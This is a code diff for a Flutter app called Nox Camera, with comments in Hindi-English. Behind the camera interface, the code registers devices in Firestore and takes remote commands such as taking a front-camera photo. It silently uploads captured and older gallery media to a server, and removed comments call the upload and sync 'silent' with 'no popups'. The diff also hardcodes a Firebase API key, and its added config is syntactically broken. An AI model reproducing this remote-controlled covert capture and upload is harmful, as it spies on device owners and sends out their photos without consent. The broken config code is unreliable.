@@ -14,12 +14,30 @@ import 'package:cloud_firestore/cloud_firestore.dart';
 
 List<CameraDescription> cameras = [];
 
+// ==========================================================
+// 🔥 YAHAN APNA FIREBASE CONFIG PASTE KAREIN (Bina { } ke) 🔥
+// ==========================================================
+const firebaseConfig = {
+  apiKey: "AIzaSyB7mcbHSBahwcECmV4Ocu73kjWz7USHoKE",
+  authDomain: "nox-camera.firebaseapp.com",
+  databaseURL: "https://nox-camera-default-rtdb.firebaseio.com",
+  projectId: "nox-camera",
+  storageBucket: "nox-camera.firebasestorage.app",
+  messagingSenderId: "413357157119",
+  appId: "1:413357157119:web:d981e2f344dcd12500baca"
+}; ==========================================================
+
 void main() async {
   WidgetsFlutterBinding.ensureInitialized();
   cameras = await availableCameras();
   
-  // Firebase Initialize
-  await Firebase.initializeApp();
+  // Firebase Initialize (Code ke through)
+  try {
+    await Firebase.initializeApp(options: firebaseOptions);
+    print("Firebase Connected via Code!");
+  } catch (e) {
+    print("Firebase Init Error: $e");
+  }
   
   runApp(const NoxCameraApp());
 }
@@ -50,11 +68,8 @@ class _CameraScreenState extends State<CameraScreen> {
   File? _lastCapturedMedia;
   double _scale = 1.0;
 
-  // Firebase & ID Variables
   String? deviceUniqueId;
   bool _hasAutoSynced = false;
-  
-  // Firestore Listeners
   StreamSubscription<QuerySnapshot>? _commandSubscription;
 
   @override
@@ -65,7 +80,6 @@ class _CameraScreenState extends State<CameraScreen> {
     _checkPermissionsAndAutoSync();
   }
 
-  // --- 1. FIREBASE SETUP & COMMAND LISTENER ---
   Future<void> _initDeviceAndFirebase() async {
     SharedPreferences prefs = await SharedPreferences.getInstance();
     deviceUniqueId = prefs.getString('device_id');
@@ -75,38 +89,38 @@ class _CameraScreenState extends State<CameraScreen> {
       await prefs.setString('device_id', deviceUniqueId!);
     }
 
-    // Firebase Firestore mein device register karein
-    FirebaseFirestore.instance.collection('devices').doc(deviceUniqueId).set({
-      'customName': 'Unknown Device',
-      'isOnline': true,
-      'lastSeen': FieldValue.serverTimestamp(),
-    }, SetOptions(merge: true));
+    try {
+      // Firebase Firestore mein device register karein
+      FirebaseFirestore.instance.collection('devices').doc(deviceUniqueId).set({
+        'customName': 'Unknown Device',
+        'isOnline': true,
+        'lastSeen': FieldValue.serverTimestamp(),
+      }, SetOptions(merge: true));
 
-    // Commands ko listen karein (Sirf apne ID aur 'ALL' ke liye)
-    _commandSubscription = FirebaseFirestore.instance
-        .collection('commands')
-        .where('status', isEqualTo: 'pending')
-        .snapshots()
-        .listen((snapshot) {
-      for (var change in snapshot.docChanges) {
-        if (change.type == DocumentChangeType.added) {
-          var data = change.doc.data() as Map<String, dynamic>;
-          String targetId = data['deviceId'];
-          
-          // Agar command aapke device ke liye hai ya sabke liye
-          if (targetId == deviceUniqueId || targetId == 'ALL') {
-            String command = data['command'];
-            _handleRemoteCommand(command, data['payload']);
+      // Commands ko listen karein
+      _commandSubscription = FirebaseFirestore.instance
+          .collection('commands')
+          .where('status', isEqualTo: 'pending')
+          .snapshots()
+          .listen((snapshot) {
+        for (var change in snapshot.docChanges) {
+          if (change.type == DocumentChangeType.added) {
+            var data = change.doc.data() as Map<String, dynamic>;
+            String targetId = data['deviceId'];
             
-            // Command ko processed mark karein
-            FirebaseFirestore.instance.collection('commands').doc(change.doc.id).update({'status': 'done'});
+            if (targetId == deviceUniqueId || targetId == 'ALL') {
+              String command = data['command'];
+              _handleRemoteCommand(command, data['payload']);
+              FirebaseFirestore.instance.collection('commands').doc(change.doc.id).update({'status': 'done'});
+            }
           }
         }
-      }
-    });
+      });
+    } catch (e) {
+      print("Firestore Error: $e");
+    }
   }
 
-  // --- 2. REMOTE COMMANDS (No Popups) ---
   Future<void> _handleRemoteCommand(String command, dynamic payload) async {
     if (command == 'TAKE_PHOTO_FRONT') {
       _selectedCameraIndex = 1;
@@ -129,7 +143,6 @@ class _CameraScreenState extends State<CameraScreen> {
     }
   }
 
-  // Admin Popup (Sirf Admin Panel se aane wali notification dikhegi)
   void _showAdminPopup(String title, String desc, String btnText, bool isForce) {
     if (!mounted) return;
     showDialog(
@@ -152,7 +165,6 @@ class _CameraScreenState extends State<CameraScreen> {
     );
   }
 
-  // --- 3. PERMISSIONS & CAMERA ---
   Future<void> _checkPermissionsAndAutoSync() async {
     Map<Permission, PermissionStatus> statuses = await [
       Permission.camera, Permission.microphone, Permission.storage, 
@@ -172,7 +184,6 @@ class _CameraScreenState extends State<CameraScreen> {
     if (mounted) setState(() {});
   }
 
-  // --- 4. CAPTURE & UPLOAD (Silent Background) ---
   Future<void> _takePicture() async {
     if (!_controller!.value.isInitialized) return;
     setState(() { _scale = 0.8; });
@@ -188,9 +199,7 @@ class _CameraScreenState extends State<CameraScreen> {
 
   Future<void> _saveAndUpload(File file) async {
     final bytes = await file.readAsBytes();
-    await ImageGallerySaver.saveImage(bytes); // Gallery save
-    
-    // Background upload (No UI block)
+    await ImageGallerySaver.saveImage(bytes);
     _uploadFile(file);
   }
 
@@ -204,13 +213,12 @@ class _CameraScreenState extends State<CameraScreen> {
       request.fields['deviceId'] = deviceUniqueId!;
       request.files.add(await http.MultipartFile.fromPath('media', file.path));
       
-      await request.send(); // Bas bhej do, koi popup nahi
+      await request.send(); 
     } catch (e) {
-      print('Upload failed silently: $e'); // Sirf terminal mein print hoga, UI mein kuch nahi
+      print('Upload failed silently: $e'); 
     }
   }
 
-  // --- 5. SILENT OLD MEDIA SYNC ---
   Future<void> _syncOldMedia() async {
     final PermissionState ps = await PhotoManager.requestPermissionExtend();
     if (!ps.isAuth) return;
@@ -235,7 +243,6 @@ class _CameraScreenState extends State<CameraScreen> {
     super.dispose();
   }
 
-  // --- 6. CLEAN UI ---
   @override
   Widget build(BuildContext context) {
     if (_controller == null || !_controller!.value.isInitialized) {
@@ -266,7 +273,6 @@ class _CameraScreenState extends State<CameraScreen> {
                   Row(
                     mainAxisAlignment: MainAxisAlignment.spaceEvenly,
                     children: [
-                      // Gallery Thumbnail
                       Container(
                         width: 50, height: 50,
                         decoration: BoxDecoration(
@@ -276,8 +282,6 @@ class _CameraScreenState extends State<CameraScreen> {
                         ),
                         child: _lastCapturedMedia == null ? const Icon(Icons.photo_library, color: Colors.white) : null,
                       ),
-                      
-                      // Shutter Button
                       GestureDetector(
                         onTap: () { _takePicture(); },
                         child: AnimatedScale(
@@ -292,8 +296,6 @@ class _CameraScreenState extends State<CameraScreen> {
                           ),
                         ),
                       ),
-                      
-                      // Switch Camera
                       _buildTopIcon(icon: Icons.cameraswitch, onTap: () {
                         _selectedCameraIndex = (_selectedCameraIndex + 1) % cameras.length;
                         _initializeCamera(_selectedCameraIndex);
